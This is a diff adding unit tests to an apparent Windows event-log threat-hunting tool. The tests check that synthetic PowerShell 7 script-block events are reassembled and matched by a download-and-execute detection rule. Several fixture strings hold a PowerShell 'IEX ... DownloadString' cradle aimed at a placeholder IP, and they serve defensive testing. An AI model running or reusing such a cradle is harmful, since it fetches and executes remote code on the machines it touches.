@@ -263,6 +263,43 @@ class ScriptBlockParts(TempDir):
         self.assertEqual(stats[0].incomplete_script_blocks, [])
 
 
+PS7, PS7_LOG = "PowerShellCore", "PowerShellCore/Operational"
+
+
+def part7(rid, num, total, text, block="{0f0f0f0f-1111-2222-3333-444444444444}", at=0):
+    return Ev(rid, T0 + timedelta(seconds=at), 4104, provider=PS7, channel=PS7_LOG,
+              data={"MessageNumber": num, "MessageTotal": total, "ScriptBlockText": text, "ScriptBlockId": block,
+                    "Path": ""})
+
+
+class PowerShell7ScriptBlocks(TempDir):
+    """Synthetic PowerShellCore/Operational 4104 events, laid out as PowerShell 7's instrumentation manifest
+    documents them (same fields as Windows PowerShell's 4104). No real PowerShell 7 log was available."""
+
+    def test_a_cradle_cut_across_powershell7_parts_is_found(self):
+        path = self.write([part7(1, 1, 2, "$x = 1; IEX (New-Object Net.WebClient).Download"),
+                           part7(2, 2, 2, "String('http://203.0.113.50/s.ps1')", at=1)], name="PowerShellCore.evtx")
+        findings, stats = hunt([path], load_builtin())
+        f = next(f for f in findings if f.rule_id == "ps-download-and-execute")
+        self.assertEqual(f.record_ids, [1, 2])
+        self.assertIn("reassembled from 2 parts", f.summary)
+        self.assertEqual(stats[0].incomplete_script_blocks, [])
+
+    def test_a_single_powershell7_block_is_matched(self):
+        path = self.write([part7(1, 1, 1, "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/s')")],
+                          name="PowerShellCore.evtx")
+        findings, _ = hunt([path], load_builtin())
+        self.assertEqual([f.record_id for f in findings if f.rule_id == "ps-download-and-execute"], [1])
+
+    def test_parts_from_the_two_channels_are_never_joined(self):
+        path = self.write([part(1, 1, 2, "IEX (New-Object Net.WebClient).Download"),
+                           part7(2, 2, 2, "String('http://203.0.113.50/s.ps1')", at=1)], name="Mixed.evtx")
+        findings, stats = hunt([path], load_builtin())
+        self.assertFalse([f for f in findings if f.rule_id == "ps-download-and-execute"])
+        self.assertEqual(sorted((b["parts_read"], b["record_ids"]) for b in stats[0].incomplete_script_blocks),
+                         [([1], [1]), ([2], [2])])
+
+
 class Sysmon(unittest.TestCase):
     S = "Microsoft-Windows-Sysmon/Operational"
 
